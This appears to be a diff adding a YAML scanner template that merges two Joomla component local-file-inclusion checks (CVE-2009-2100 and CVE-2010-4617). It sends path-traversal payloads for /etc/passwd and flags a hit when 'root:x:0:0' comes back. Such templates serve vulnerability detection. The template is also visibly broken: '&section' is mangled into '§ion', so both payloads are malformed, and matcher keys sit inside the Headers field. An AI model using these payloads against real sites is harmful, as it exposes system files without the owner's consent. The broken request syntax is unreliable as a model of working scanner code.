@@ -1,0 +1,70 @@
+Id:
+VulnIde: 'vuln-Tss-21062'
+Name: 'Joomla！组件com_Project fork 2.0.10 -本地文件包含CVE-2009-2100_Joomla! Component com_Proj'
+CVEId: 'CVE-2009-2100'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/index.php?option=$payload'
+    Headers: |-
+      matchers-condition: and
+      matchers: 
+    Payloads:
+      - 'com_projectfork§ion=../../../../../../../../etc/passwd'
+      - 'com_jotloader§ion=../../../../../../../../../../../../../../etc/passwd%00'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（2 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /index.php，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-cve-2009-2100.yaml | Joomla！组件com_Project fork 2.0.10 -本地文件包含CVE-2009-2
+  - vuln-cve-2010-4617.yaml | Joomla！组件JotPlayer 2.2.1 -本地文件包含CVE-2010-4617_Joom
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  https://nvd.nist.gov/vuln/detail/CVE-2009-2100 https://www.cvedetails.com/cve/CVE-2009-2100
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Joomla！组件com_Project fork 2.0.10 -本地文件包含CVE-2009-2100_Joomla! Component com_Proj
+    Description: |
+      【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /index.php，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-cve-2009-2100.yaml | Joomla！组件com_Project fork 2.0.10 -本地文件包含CVE-2009-2
+      - vuln-cve-2010-4617.yaml | Joomla！组件JotPlayer 2.2.1 -本地文件包含CVE-2010-4617_Joom
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x2)
+    Description: |
+      Merged from 2 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
